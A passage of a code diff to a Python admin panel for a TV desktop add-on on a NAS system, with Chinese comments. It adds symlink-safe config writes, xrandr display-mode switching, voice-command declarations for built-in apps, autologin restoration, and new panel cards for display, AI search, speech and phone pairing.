_KDE_NET_WM_WINDOW_TYPE_OVERRIDE，openbox 当作不受管理的置顶\n# 窗口，mpv 的 --ontop 叠层会被压在下面）；也不能用 fullscreen\n# （全屏窗口在最高层）。改用 openbox 应用规则去边框。\nRC=/usr/local/bin/fnos-tv-openbox-rc.xml\nif [ -f "$RC" ]; then\n    exec openbox --config-file "$RC"\nfi\nexec openbox-session\n'
 
 def ensure_tv_assets():
     """把随包发布的 TV 素材（背景图 / 入口图标）部署到 /usr/local/share。
@@ -3039,17 +3911,19 @@ def _write_media_tv_user_config():
     data.setdefault("subtitle_language", "zh-CN")
     data.setdefault("audio_language", "zh-CN")
     try:
-        parent = os.path.dirname(path)
-        os.makedirs(parent, mode=0o700, exist_ok=True)
-        atomic_write(path, json.dumps(data, ensure_ascii=False, indent=2), mode=0o600)
+        # 审计 2026-12-09（F-07）：父目录 ~/.config/fn-media-tv 以前是
+        # makedirs + 直接 chown/chmod，链接会被跟随。改走 safe_paths。
         pw = pwd.getpwnam(user)
-        os.chown(parent, pw.pw_uid, pw.pw_gid)
-        os.chmod(parent, 0o700)
-        os.chown(path, pw.pw_uid, pw.pw_gid)
-        os.chmod(path, 0o600)
+        body = json.dumps(data, ensure_ascii=False, indent=2)
+        safe_paths.write_file(path, body, mode=0o600,
+                              uid=pw.pw_uid, gid=pw.pw_gid, dir_mode=0o700,
+                              log=log)
         log("影视TV 用户配置已写入：%s（server=%s）"
             % (path, data.get("server") or "未设置"))
         return True
+    except safe_paths.UnsafePath as exc:
+        log("影视TV 用户配置目录不安全，已拒绝写入：%s" % exc)
+        return False
     except (OSError, KeyError) as exc:
         log("影视TV 用户配置写入失败：%r" % (exc,))
         return False
@@ -3159,6 +4033,144 @@ EndSection
         return False
 
 
+def _tv_desktop_user():
+    """面板视角的桌面用户（配置里写的，没写就自动挑一个）。"""
+    try:
+        user = str(read_conf().get("user") or "").strip()
+    except Exception:                             # noqa: BLE001 — 配置读不到也要能用
+        user = ""
+    return user or detect_user()
+
+
+def display_xrandr(args, timeout=15):
+    """以桌面用户身份跑 xrandr。
+
+    面板是 root，DISPLAY / XAUTHORITY 都不在自己身上；而「这台显示器支持哪些
+    档位」只有接到那个 X 会话上才看得到，所以必须 runuser 过去。
+    """
+    user = _tv_desktop_user()
+    try:
+        uid = pwd.getpwnam(user).pw_uid
+        home = user_home(user)
+    except KeyError:
+        return 127, "找不到桌面用户：%r" % (user,)
+    return run(["runuser", "-u", user, "--", "env",
+                "DISPLAY=:0", "XAUTHORITY=%s/.Xauthority" % home,
+                "XDG_RUNTIME_DIR=/run/user/%d" % uid] + list(args),
+               timeout=timeout)
+
+
+def native_apps_running():
+    """当前有没有原生电视应用正在跑（影视TV / 音乐TV / 红果……）。
+
+    为什么要问：这些应用的窗口尺寸在启动那一刻按屏高/屏宽定死（影视TV 直接
+    setFixedSize），中途换分辨率它们不会自己重排，画面会超出屏幕。面板切档前
+    先看一眼，切换后如实提醒「退出重进才会按新尺寸重排」，而不是让用户对着一
+    屏错位的画面猜。
+    """
+    pids = []
+    try:
+        names = os.listdir("/proc")
+    except OSError:
+        return []
+    for name in names:
+        if not name.isdigit():
+            continue
+        try:
+            with open("/proc/%s/cmdline" % name, "rb") as fh:
+                raw = fh.read(4096)
+        except OSError:
+            continue
+        if not raw:
+            continue
+        toks = [t.decode("utf-8", "replace") for t in raw.split(b"\0") if t]
+        for tok in toks:
+            base = os.path.basename(tok)
+            if not base.endswith("-run"):
+                continue
+            # 启动器是 `sh -c .../fn-xxx-run` 起的，argv[0] 是 sh，所以按整条
+            # 命令行里的每个 token 认；本应用自己的 *-run 不算。
+            if "/var/apps/fnos-desktop" in tok:
+                continue
+            pids.append(base)
+            break
+    return sorted(set(pids))
+
+
+def display_state():
+    """当前输出/档位/可选档位 + 面板里存的设置（给「显示」卡片用）。"""
+    if tv_display is None:
+        return {"ok": False, "error": "显示模块未加载：%s"
+                % (DISPLAY_IMPORT_ERROR or "未知原因")}
+    _rc, out = display_xrandr(["xrandr"], timeout=10)
+    outs = tv_display.parse_xrandr_modes(out)
+    name, info = tv_display.find_output(outs)
+    if not info:
+        return {"ok": False, "error": "没检测到已接显示器的输出（电视关了或线松了？）"}
+    cur = info.get("current") or (None, None)
+    conf = tv_display.read_conf(tv_display.DISPLAY_CONF)
+    want = tv_display.desired_mode(conf, os.environ)
+    modes = []
+    for res, rates in info.get("modes") or []:
+        modes.append({"res": res, "rates": sorted({round(r[0], 2) for r in rates},
+                                                  reverse=True),
+                      "wide": tv_display.is_wide_16_9(res)})
+    auto = tv_display.decide(outs, "auto")
+    return {
+        "ok": True, "output": name,
+        "current": cur[0], "rate": cur[1],
+        "preferred": info.get("preferred"),
+        "want": want, "modes": modes,
+        "auto": ("%s@%g" % (auto["res"], auto["hz"])) if auto.get("res") else "",
+    }
+
+
+def display_apply(mode):
+    """保存并立即应用。mode：auto / max / off / WxH@hz / WxH。"""
+    if tv_display is None:
+        raise ValueError("显示模块未加载：%s" % (DISPLAY_IMPORT_ERROR or "未知原因"))
+    mode = str(mode or "auto").strip() or "auto"
+    _rc, out = display_xrandr(["xrandr"], timeout=10)
+    outs = tv_display.parse_xrandr_modes(out)
+    _name, info = tv_display.find_output(outs)
+    if not info:
+        raise ValueError("没检测到已接显示器的输出")
+    low = mode.lower()
+    if low not in ("auto", "max", "off"):
+        res, hz = tv_display.parse_display_target(mode, info)
+        if not res:
+            raise ValueError("这台显示器没有这个档位：%s" % mode)
+        mode = ("%s@%g" % (res, hz)) if hz else res
+    conf = tv_display.read_conf(tv_display.DISPLAY_CONF)
+    conf["mode"] = mode
+    conf["updated"] = time.strftime("%Y-%m-%d %H:%M:%S")
+    try:
+        os.makedirs(os.path.dirname(tv_display.DISPLAY_CONF), exist_ok=True)
+        atomic_write(tv_display.DISPLAY_CONF,
+                     json.dumps(conf, ensure_ascii=False), mode=0o644)
+    except OSError as exc:
+        raise ValueError("写显示配置失败：%s" % exc)
+    # 立刻生效，不等启动器下一次复查
+    decision = tv_display.decide(outs, mode)
+    if decision["res"] and decision["switch"]:
+        args = ["xrandr", "--output", decision["output"], "--mode", decision["res"]]
+        if decision["hz"]:
+            args += ["--rate", "%.2f" % decision["hz"]]
+        rc, out2 = display_xrandr(args, timeout=20)
+        if rc != 0:
+            log("显示模式切换失败：%s" % out2.strip()[:200])
+            raise ValueError("切换失败：%s" % out2.strip()[:120])
+        log("显示模式已切到 %s@%s（%s）"
+            % (decision["res"], decision["hz"], decision["why"]))
+    state = display_state()
+    running = native_apps_running()
+    if running and decision.get("switch"):
+        # 应用窗口尺寸是启动时定死的，换档后它们会错位
+        state["warn"] = ("已切换。%s 还开着，它们按旧尺寸画的，退出重进才会排满新屏幕。"
+                        % "、".join(running[:3]))
+    return state
+
+
 # ---------------------------------------------------- 自 ship 部署文件清单
 
 # 单一权威：本应用自己往系统里放的所有文件（都不属于任何 apt 包）。
@@ -3173,6 +4185,7 @@ SHIP_MANIFEST = SHIP_STATE_DIR + "/ship_files.txt"
 SHIP_PATHS = [
     # /usr/local/bin 下的可执行与模块：会话运行期只认这里（升级会删掉 /var/apps 重来）
     TV_LAUNCHER,
+    "/usr/local/bin/tv_display.py",
     TV_SESSION,
     "/usr/local/bin/fnos-tv-openbox-rc.xml",
     LIVE_NATIVE_RUN,
@@ -3299,20 +4312,19 @@ def ensure_compositor():
 
 # 精简版不再随包发的语音资源。老版本装过就会一直留在
 # /usr/local/share/fnos-tv 里——那目录不在包内，卸载/升级都不会自动清。
-#   sense-voice      228MB 识别模型（引擎已下线，只剩 Vosk）
-#   sherpa_onnx*     44MB 推理库（只有 SenseVoice 用它）
 #   srt_tools + bin/srt*、bin/tqdm   srt 包的命令行小工具，我们不用
 # 注意 srt.py 和 tqdm 必须留着：vosk 的 __init__ 里 import 了它们，删了
-# 连 import vosk 都会失败（实测 2026-12-08）。所以只清 CLI 工具与 sherpa。
-LEGACY_VOICE_DIRS = ("sense-voice", "voice-py/sherpa_onnx",
-                     "voice-py/sherpa_onnx.libs", "voice-py/srt_tools")
+# 连 import vosk 都会失败（实测 2026-12-08）。所以只清 CLI 工具。
+# sense-voice 与 voice-py/sherpa_onnx 现在由面板「语音模型」按需下载，
+# 是用户自己下的资产：升级时必须留着，删掉等于让人重下 250MB。
+LEGACY_VOICE_DIRS = ("voice-py/srt_tools",)
 LEGACY_VOICE_FILES = ("voice-py/bin/srt", "voice-py/bin/srt-deduplicate",
                       "voice-py/bin/srt-fixed-timeshift",
                       "voice-py/bin/srt-linear-timeshift",
                       "voice-py/bin/srt-lines-matching", "voice-py/bin/srt-mux",
                       "voice-py/bin/srt-normalise", "voice-py/bin/srt-play",
                       "voice-py/bin/srt-process", "voice-py/bin/tqdm")
-LEGACY_VOICE_GLOBS = ("voice-py/sherpa_onnx-*.dist-info",)
+LEGACY_VOICE_GLOBS = ()
 
 
 def _path_mb(path):
@@ -3370,6 +4382,12 @@ def keep_voice_assets():
 
 def ensure_tv_session():
     """部署 TV 桌面的会话入口与启动器（install 时与升级补装时都会跑）。"""
+    # 旧版随包模型必须在 ensure_tv_assets 重铺资源前搬走：那个目录是随包
+    # 资源，安装时会被整体清掉重建，晚一步就没得搬了。
+    try:
+        voice_migrate_legacy()
+    except Exception as _exc:          # noqa: BLE001 — 迁移失败不挡安装
+        log("旧版语音模型迁移异常：%r" % (_exc,))
     ensure_display_gpu_xorg()
     ensure_tv_assets()
     try:
@@ -3500,6 +4518,14 @@ def ensure_tv_session():
         ("wake_word.py", "fnos-tv-wake-word.py", 0o755),
         # 麦克风选源 + 回声消除：语音键和唤醒共用，少一份就有一路听回环
         ("tv_audio_sources.py", "tv_audio_sources.py", 0o644),
+        # 语音能力声明：启动器/面板共用的 schema 与匹配（纯标准库，0644 即可）
+        ("fnos_tv_voice_registry.py", "fnos_tv_voice_registry.py", 0o644),
+        # socket / http 落地调用器（启动器用 QProcess 起，必须可执行）
+        ("voice_call.py", "fnos-tv-voice-call", 0o755),
+        # 应用安装时登记自己语音能力的 CLI（第三方应用的 install_callback 调）
+        ("tv_voice_register.py", "fnos-tv-voice-register", 0o755),
+        # 显示模式：解析 xrandr / 挑档位 / 读写 display.json，启动器与面板共用
+        ("tv_display.py", "tv_display.py", 0o644),
     )
     for src_name, dst_name, mode in voice_files:
         src_path = os.path.join(APPDEST, "server", src_name)
@@ -3538,6 +4564,10 @@ def ensure_tv_session():
     freed = keep_voice_assets()
     if freed > 0:
         log("精简版语音资源回收 %.0fMB" % freed)
+    try:
+        voice_migrate_legacy()
+    except Exception as _exc:          # noqa: BLE001 — 迁移失败不挡安装
+        log("旧版语音模型迁移异常：%r" % (_exc,))
     # 目录已存在时上面的拷贝整段跳过，但可执行位必须每次都对上：升级到这里
     # 的用户，tts 目录是上一版留下的 644 二进制，合成会直接 EACCES。
     tts_bin = "/usr/local/share/fnos-tv/tts/espeak-ng"
@@ -3671,12 +4701,155 @@ def default_tv_app_entries():
     # 相册是本地后端。三者的部署都在 ensure_tv_session() 里完成。
     return [
         {"name": "影视TV", "type": "native", "cmd": MEDIA_TV_RUN,
-         "icon": "media.png", "added_by": TV_ENTRY_DEFAULT},
+         "icon": "media.png", "added_by": TV_ENTRY_DEFAULT,
+         "voice": default_voice_decl("影视TV")},
         {"name": "直播", "type": "native", "cmd": LIVE_NATIVE_RUN,
-         "icon": "live.png", "added_by": TV_ENTRY_DEFAULT},
+         "icon": "live.png", "added_by": TV_ENTRY_DEFAULT,
+         "voice": default_voice_decl("直播")},
         {"name": "相册", "url": "http://127.0.0.1:8766/", "icon": "photos.png",
          "added_by": TV_ENTRY_DEFAULT},
     ]
+
+
+# 内置应用自己的语音声明。它们是这套接口的第一批用户——桌面代码里没有
+# 任何一行写着「影视TV/音乐tv/直播」，全靠下面这几条声明路由，所以第三方
+# 应用能做的事，内置应用也走同一条路（见 fnos_tv_voice_registry.py 的注释）。
+DEFAULT_VOICE_DECLS = {
+    "影视TV": {
+        "kinds": ["video"],
+        "keywords": ["影视", "电影", "电视剧", "剧集", "影片", "片子"],
+        "detect": ["media-tv"],
+        "search": {
+            "args": ["--search", "{q}", "--autoplay"],
+            "socket": "/tmp/fnos-tv-mediatv-{uid}.sock",
+            "payload": {"search": "{q}", "autoplay": True},
+            "timeout": 6,
+        },
+    },
+    "直播": {
+        "kinds": ["live"],
+        "keywords": ["直播", "频道", "电视台", "央视", "卫视"],
+        "detect": ["live-native", "fnos-tv-live"],
+        "search": {"args": ["--channel", "{q}"]},
+    },
+    "音乐tv": {
+        "kinds": ["music"],
+        "keywords": ["歌曲", "歌", "音乐", "歌手", "专辑", "听歌", "单曲"],
+        "detect": ["voice-music", "fn-music-tv", "music_voice"],
+        "search": {
+            "run": "/usr/local/bin/fnos-tv-voice-music.py",
+            "args": ["--query", "{q}"],
+            "socket": "/tmp/fnos-tv-music-{uid}.sock",
+            "payload": {"query": "{q}"},
+            "timeout": 30,
+        },
+        "roam": {
+            "words": ["随便放", "随便听", "随便来点", "放首歌", "来首歌", "来点音乐"],
+            "run": "/usr/local/bin/fnos-tv-voice-music.py",
+            "args": ["--roam"],
+            "socket": "/tmp/fnos-tv-music-{uid}.sock",
+            "payload": {"roam": True},
+            "timeout": 8,
+        },
+        "pages": {
+            "favorites": {
+                "words": ["我的收藏", "收藏", "我喜欢的歌", "红心歌单"],
+                "run": "/usr/local/bin/fnos-tv-voice-music.py",
+                "args": ["--page", "favorites"],
+                "socket": "/tmp/fnos-tv-music-{uid}.sock",
+                "payload": {"page": "favorites"},
+                # 「播放我收藏的歌曲」：同一页打开后直接开播，不用用户再按
+                "play": {"args": ["--play"], "payload": {"play": True}},
+                "timeout": 8,
+            },
+            "daily": {
+                "words": ["每日推荐", "今天听什么", "每日歌单"],
+                "run": "/usr/local/bin/fnos-tv-voice-music.py",
+                "args": ["--page", "daily"],
+                "socket": "/tmp/fnos-tv-music-{uid}.sock",
+                "payload": {"page": "daily"},
+                "play": {"args": ["--play"], "payload": {"play": True}},
+                "timeout": 8,
+            },
+        },
+    },
+}
+
+
+def default_voice_decl(name):
+    """内置应用名对应的声明（深拷贝，避免调用方改到常量）。"""
+    raw = DEFAULT_VOICE_DECLS.get(name)
+    if not raw:
+        return None
+    if voice_registry is None:
+        return json.loads(json.dumps(raw, ensure_ascii=False))
+    return voice_registry.normalize_voice(
+        json.loads(json.dumps(raw, ensure_ascii=False)), name)
+
+
+def _fill_voice_play(voice, default_pages):
+    """把默认声明里各页的 play 参数补进已有声明（只补缺，不覆盖用户写法）。"""
+    if not isinstance(voice, dict) or not isinstance(default_pages, dict):
+        return False
+    pages = voice.get("pages")
+    if not isinstance(pages, dict):
+        return False
+    touched = False
+    for name, page in pages.items():
+        want = default_pages.get(name) or {}
+        want_play = want.get("play") if isinstance(want, dict) else None
+        if not want_play or not isinstance(page, dict) or page.get("play"):
+            continue
+        page["play"] = want_play
+        touched = True
+    return touched
+
+
+def ensure_voice_decls():
+    """给老清单里的内置应用补上语音声明（一次性、幂等）。
+
+    2.5.0 之前清单里没有 voice 字段，启动器只能靠写死的名字分支。补上之后
+    内置应用和第三方应用走同一条声明式路径；用户自己删掉的声明不强行加回
+    （只在完全没有该字段时补）。
+    """
+    try:
+        with open(TV_APPS_CONF, encoding="utf-8") as fh:
+            data = json.load(fh)
+    except (OSError, ValueError):
+        return False
+    apps = data.get("apps")
+    if not isinstance(apps, list):
+        return False
+    changed = []
+    for app in apps:
+        if not isinstance(app, dict):
+            continue
+        name = str(app.get("name") or "").strip()
+        if name not in DEFAULT_VOICE_DECLS:
+            continue
+        decl = default_voice_decl(name)
+        if not decl:
+            continue
+        if "voice" not in app:
+            app["voice"] = decl
+            changed.append(name)
+            continue
+        # 已有声明也要往前补：老清单里「我的收藏」只有「打开页」，
+        # 缺 "play" 就永远开不了播（「播放我收藏的歌」只开页那半个毛病）。
+        if _fill_voice_play(app.get("voice"), decl.get("pages") or {}):
+            changed.append(name)
+    if not changed:
+        return False
+    try:
+        with _TV_APPS_LOCK:
+            atomic_write(TV_APPS_CONF, json.dumps(data, ensure_ascii=False, indent=2),
+                         mode=0o644)
+            sync_tv_conf_mirror()
+    except OSError as exc:
+        log("补语音声明失败：%r" % (exc,))
+        return False
+    log("已给内置应用补语音声明：%s" % "、".join(changed))
+    return True
 
 
 def default_tv_apps():
@@ -3743,6 +4916,12 @@ def ensure_tv_apps_conf():
             migrate_tv_apps_schema()
         except Exception as exc:                     # noqa: BLE001
             log("清单版本迁移异常：%r" % (exc,))
+        try:
+            # 2.5.0：老清单里没有 voice 字段，内置应用补上声明，之后启动器
+            # 全靠声明路由（写死名字的那几条只在没有声明时兜底）。
+            ensure_voice_decls()
+        except Exception as exc:                     # noqa: BLE001
+            log("补语音声明异常：%r" % (exc,))
         sync_tv_conf_mirror()
         return True
     default = default_tv_apps()
@@ -5549,6 +6728,22 @@ def desktop_action(action):
             os.unlink("/run/fnos-desktop/desktop-stopped")
         except OSError:
             pass
+        # 电视没有键鼠，lightdm 停在登录框等于没开机。关开机自启时 apply_autostart(0)
+        # 会顺手把 drop-in 里的 autologin 摘掉（那是为了「别被别的服务拉起来就卡登录框」），
+        # 所以点「开启桌面」这一下必须先把自动登录补回来。
+        # 真机证据（laomi 2.5.11 21:40）：只 start lightdm，会话是 lightdm 自己的
+        # greeter（session c466），屏幕上一片登录框，用户看到的就是「没画面 / 一串乱码」。
+        try:
+            conf = read_conf()
+            if conf.get("de", "tv") == "tv":
+                ensure_session_entry(conf.get("de", "tv"))
+                body = lightdm_dropin_body(conf.get("root_login", "0"),
+                                           conf.get("de", "tv"))
+                if body:
+                    atomic_write(LIGHTDM_DROPIN, "[Seat:*]\n" + body)
+                    log("开启桌面前已补齐自动登录：用户 %s" % conf.get("user", ""))
+        except Exception as exc:                  # noqa: BLE001
+            log("开启桌面前补自动登录失败：%r" % (exc,))
         rc, out = systemctl("start", "lightdm", timeout=60)
         log("启动桌面 rc=%s" % rc)
         if rc != 0:
@@ -6210,7 +7405,7 @@ def collect_status():
 
     return {
         "app": APP, "version": _detect_version(),
-        "conf": dict({k: conf[k] for k in DEFAULTS}, panel_pwd=""),
+        "conf": redact_conf(conf),
         "panel_pwd_set": bool(conf.get("panel_pwd")),
         "de_label": DE_MAP[de][0] if de in DE_MAP else de,
         "de_ready": bool(de_ready),
@@ -6330,6 +7525,22 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
   <div id="msg"></div>
 </div>
 
+<div class="card" data-tab="basic">
+  <h2>显示模式</h2>
+  <div class="row">
+    <label>当前</label><span id="dpCur" class="badge b-off">读取中</span>
+    <span id="dpAuto" class="sub"></span>
+  </div>
+  <div class="row">
+    <label>切到</label>
+    <select id="dpMode" style="min-width:260px"></select>
+    <button id="dpSave">应用</button>
+    <span id="dpMsg" class="sub"></span>
+  </div>
+  <p class="hint">默认「自动」：只在 16:9 里选，且刷新率 ≥50Hz 的档位中取面积最大的一个 —— 4K60 的屏自动上 4K，4K 只有 30Hz 的屏自动退回 1080p60（低刷下光标和翻页会明显拖）。
+    切换立即生效，下次开机也照这个走；选「不调整」则谁都不许改当前模式。想回到以前的画面就选 <code>1920x1080 @ 60Hz</code>。</p>
+</div>
+
 <div class="card" data-tab="apps">
   <h2>AI 助手</h2>
   <div class="row">
@@ -6345,7 +7556,38 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
     <span class="hint" id="aiKeyHint"></span></div>
   <div class="row"><label>模型</label>
     <input type="text" id="aiModel" placeholder="gpt-4o-mini / qwen-plus / qwen2.5:7b"
-           style="flex:1;min-width:280px"></div>
+           style="flex:1;min-width:280px">
+    <button id="aiProbe" class="ghost">测试连接</button>
+    <button id="aiModels" class="ghost">获取模型</button>
+    <span class="hint" id="aiProbeMsg"></span></div>
+  <div class="row" id="aiModelRow" style="display:none"><label>可选模型</label>
+    <input type="text" id="aiModelFilter" placeholder="筛选（模糊）"
+           style="max-width:180px" oninput="aiFilterModels()">
+    <select id="aiModelSel" style="flex:1;min-width:260px"></select>
+    <span class="hint" id="aiModelCount"></span></div>
+  <div class="row"><label>联网搜索</label>
+    <select id="aiSearch" style="min-width:110px">
+      <option value="1">开（先查资料再答）</option>
+      <option value="0">关（只靠模型自己）</option>
+    </select>
+    <select id="aiSearchEngine" style="min-width:150px">
+      <option value="auto">自动挑（有 key 优先）</option>
+      <option value="tavily">Tavily（要 key）</option>
+      <option value="bocha">博查（要 key，中文好）</option>
+      <option value="searxng">SearXNG（自建实例）</option>
+      <option value="so">360 搜索（免 key）</option>
+      <option value="baidu">百度（免 key，慢）</option>
+    </select>
+    <span class="hint" id="aiSearchMsg">免 key 用 360，实测 0.5 秒</span></div>
+  <div class="row"><label></label>
+    <input type="text" id="aiSearchKey" placeholder="搜索 API 密钥（Tavily / 博查，留空=不改）"
+           style="flex:1;min-width:280px">
+    <span class="hint" id="aiSearchKeyHint"></span></div>
+  <div class="row"><label></label>
+    <input type="text" id="aiSearchBase" placeholder="SearXNG 实例地址（自建才填，如 http://127.0.0.1:8080）"
+           style="flex:1;min-width:280px">
+    <input type="text" id="aiCity" placeholder="默认城市（如 成都）" style="max-width:180px">
+    <span class="hint">问天气时自动查 Open-Meteo，免 key</span></div>
   <div class="row"><label>系统提示</label>
     <input type="text" id="aiPrompt" placeholder="留空=默认（回答简短、适合电视一屏读完）"
            style="flex:1;min-width:280px"></div>
@@ -6361,6 +7603,21 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
     <button id="aiClear" class="ghost">清空</button>
   </div>
   <div id="aiMsg" class="hint">走你填的外部接口，本机不再装任何 AI 命令行工具。</div>
+</div>
+
+<div class="card" data-tab="apps">
+  <h2>回答语音</h2>
+  <div class="row">
+    <label>当前</label><span id="ttSt" class="badge b-off">读取中</span>
+    <span class="hint" id="ttNote"></span>
+  </div>
+  <div class="row"><label>音色</label>
+    <select id="ttVoice" style="flex:1;min-width:300px"></select>
+    <button id="ttSave">保存</button>
+    <button id="ttTest" class="ghost">在电视上试听</button>
+    <span class="hint" id="ttMsg"></span></div>
+  <p class="hint">回答走微软神经语音（播音腔），一句 1~2 秒出声；断网自动退回本机机械音。
+    换音色只影响之后的回答，不用重启桌面。试听会直接在电视上念一句。</p>
 </div>
 
 <div class="card" data-tab="basic">
@@ -6541,6 +7798,16 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
 </div>
 
 <div class="card" data-tab="apps">
+  <h2>手机遥控</h2>
+  <p class="hint">手机 App 第一次连电视要在同一局域网里「扫设备」。为了不让同网段随便一台机器都能遥控，电视默认只在开机后的前 10 分钟接受新设备配对；之后要给新手机配，点下面的按钮开一个 2 分钟的窗口（老手机连过的不受影响）。</p>
+  <div class="row">
+    <button id="pairOpen" class="ghost">允许新手机配对（2 分钟）</button>
+    <span id="pairState" class="sub">读取中</span>
+  </div>
+  <div id="pairMsg"></div>
+</div>
+
+<div class="card" data-tab="apps">
   <h2>直播源</h2>
   <p class="hint">电视上「直播」应用用的聚合源地址。在这里填一次并保存，电视打开「直播」会自动使用，遥控器不用再输入。</p>
   <div class="row">
@@ -6554,15 +7821,16 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
 
 <div class="card" data-tab="apps">
   <h2>语音输入</h2>
-  <p class="hint">电视应用页的虚拟键盘上有「语音」键（键盘 F8 也可以）：说中文，停顿约 1 秒自动结束，识别结果直接写进当前输入框。录音与识别都在电视本机完成，面板这里只配引擎。默认用随包内置的 Vosk 中文小模型（66MB，装完就能离线用）；想更准可以在下面填自己的 OpenAI 兼容识别接口。</p>
+  <p class="hint">电视应用页的虚拟键盘上有「语音」键（键盘 F8 也可以）：说中文，停顿约 1 秒自动结束，识别结果直接写进当前输入框。录音与识别都在电视本机完成，面板这里只配引擎。Vosk 中文小模型（66MB）随包装好，任何情况下都能兜底；想要更准、带标点，去下面「语音模型」里下载 SenseVoice，装好后「自动」会优先用它。也可以填自己的 OpenAI 兼容识别接口。</p>
   <div class="row">
     <label><input type="checkbox" id="voiceOn" style="width:auto"> 启用语音输入</label>
     <label>识别引擎</label>
     <select id="voiceEngine">
-      <option value="auto">自动（有 HTTP 地址就用 HTTP，否则用本机 Vosk）</option>
+      <option value="auto">自动（有 HTTP 地址就用 HTTP，否则 SenseVoice → 内置 Vosk）</option>
+      <option value="sensevoice">本机 SenseVoice（需下载，更准、带标点）</option>
       <option value="http">HTTP（OpenAI 兼容 /v1/audio/transcriptions）</option>
       <option value="command">本机命令（{wav} 占位）</option>
-      <option value="vosk">本地 Vosk 模型（随包内置）</option>
+      <option value="vosk">本地 Vosk 模型（随包内置，兜底）</option>
     </select>
   </div>
   <div class="row">
@@ -6583,7 +7851,8 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
   </div>
   <div class="row">
     <label>Vosk 模型目录</label>
-    <input type="text" id="voiceVosk" placeholder="/usr/local/share/vosk-model-small-cn" style="min-width:360px">
+    <input type="text" id="voiceVosk" placeholder="/usr/local/share/fnos-tv/vosk-model-small-cn-0.22" style="min-width:360px">
+    <span class="hint">留空 = 随包内置那份</span>
     <label>麦克风设备</label>
     <input type="text" id="voiceDevice" placeholder="留空 = 系统默认" style="min-width:220px">
   </div>
@@ -6602,6 +7871,25 @@ pre{background:#1e1e1e;color:#d6d6d6;padding:12px;border-radius:6px;max-height:2
   </div>
   <div class="row"><label>当前状态</label><span id="voiceState" class="sub">读取中</span></div>
   <div id="voiceMsg"></div>
+</div>
+
+<div class="card" data-tab="apps">
+  <h2>语音模型</h2>
+  <p class="hint">Vosk 中文小模型随包装好，兜底用；SenseVoice 识别更准、带标点（中英日韩粤），模型 239MB + 推理库 14MB，需要在这里点下载。下载先写临时文件，sha256 校验通过才装进系统目录；装好后「自动」引擎优先用它，换回 Vosk 只需点一下。</p>
+  <div id="vmList"><div class="hint">读取中…</div></div>
+  <div class="row" id="vmProgRow" style="display:none">
+    <label>进度</label>
+    <div class="bar"><i id="vmBar"></i></div>
+    <span id="vmPct" class="sub">0%</span>
+    <button id="vmCancel" class="ghost">取消</button>
+  </div>
+  <div id="vmMsg"></div>
+  <div class="row">
+    <label>推理线程</label>
+    <input type="number" id="vmThreads" min="1" max="8" step="1" value="3" style="width:80px">
+    <span class="hint">SenseVoice 解码线程数，4 核小机器 3 最稳（更多线程内存翻倍、速度提升有限）</span>
+    <button id="vmSaveThreads" class="ghost">保存</button>
+  </div>
 </div>
 
 <div class="card" data-tab="apps">
@@ -6657,17 +7945,36 @@ function msg(id,text,ok){var e=$(id);if(e){e.innerHTML='<span class="'+(ok?'ok':
 // 请求都失败。以前一失败就写死一句红字「无法连接面板服务」，面板回来以后也
 // 不重试——真机反馈：装完页面一直停在「桌面已关闭 / 无图形会话 / 无法连接
 // 面板服务」，其实桌面早就起来了，得手动刷新才看得到。
-var panelOffline=false, panelOfflineSince=0;
-function panelOfflineTick(){
+var panelOffline=false, panelOfflineSince=0, panelFailStreak=0, panelLastErr='';
+function panelOfflineTick(err){
   var now=Date.now();
+  panelFailStreak++;
+  if(err){panelLastErr=(err&&(err.message||err))||'请求失败';}
   if(!panelOffline){panelOffline=true;panelOfflineSince=now;}
   var secs=Math.round((now-panelOfflineSince)/1000);
   var st=$('st');
   if(st){st.textContent='面板重启中';st.className='badge b-busy';}
   setIfChanged($('sess'),'等待面板恢复（已 '+secs+' 秒）',true);
-  setIfChanged($('msg'),'<span class="ok">面板正在重启，恢复后本页会自动更新，不用手动刷新</span>',false);
+  // 真机上踩过：面板确实回来了，页面却一直停在「重启中」——它只是每 2 秒
+  // 重试，会话/缓存里那份旧页面拿到的还是旧响应，永远翻不回来。所以连着失败
+  // 5 次（约 10 秒）就自己强制重载一次；同时把最近一次错误原文写出来，
+  // 下次再出问题能直接看出是超时，还是拿到了一段非 JSON（例如网关的
+  // invalid token 页）。
+  if(panelFailStreak>=5&&panelFailStreak%5===0){
+    try{
+      var last=parseInt(sessionStorage.getItem('fnosTvReloadAt')||'0',10);
+      if(!last||now-last>15000){
+        sessionStorage.setItem('fnosTvReloadAt',String(now));
+        location.reload();
+        return;
+      }
+    }catch(e){ location.reload(); return; }
+  }
+  setIfChanged($('msg'),'<span class="ok">面板正在重启，恢复后本页会自动更新，不用手动刷新</span>'
+    +(panelLastErr?'<br><span class="hint">最近一次错误：'+esc(panelLastErr)+'</span>':''),false);
 }
 function panelOnline(){
+  panelFailStreak=0;panelLastErr='';
   if(!panelOffline)return;
   panelOffline=false;panelOfflineSince=0;
   setIfChanged($('msg'),'<span class="ok">面板已恢复连接</span>',false);
@@ -6678,6 +7985,11 @@ function refresh(){
     return r.json();}).then(function(s){
     if(s.auth_required){location.href='/login';return;}
     panelOnline();
+    // 这一段整块兜住异常：以前只因为页面里少了一个元素（历史遗留的
+    // 环境状态小字 curDe 早被模板删掉，JS 还在给它赋值），每次 /api/status
+    // 成功都在这里抛 TypeError，被末尾的 catch 当成「连不上面板」，于是面板
+    // 明明好好的，页面却每一轮都闪回「面板重启中」——真机截图就是这么来的。
+    try{
     var st=$('st');
     var LST={'active':'桌面运行中','inactive':'桌面已关闭',
              'deactivating':'正在关闭（卡住）','activating':'正在开启',
@@ -6747,7 +8059,6 @@ function refresh(){
     var deTxt=s.de_label+(s.de_ready?'（已就绪）':'（未装齐）');
     if(s.de_files_missing&&s.de_files_missing.length)
       deTxt=s.de_label+'（文件缺失 '+s.de_files_missing.length+' 项，无法登录）';
-    $('curDe').textContent=deTxt;
     var t=[['桌面环境',deTxt],
       ['X 与 LightDM',s.base_ready?'已就绪':'未安装'],
       ['开机自启',s.lightdm_enabled?'已开启':'已关闭'],
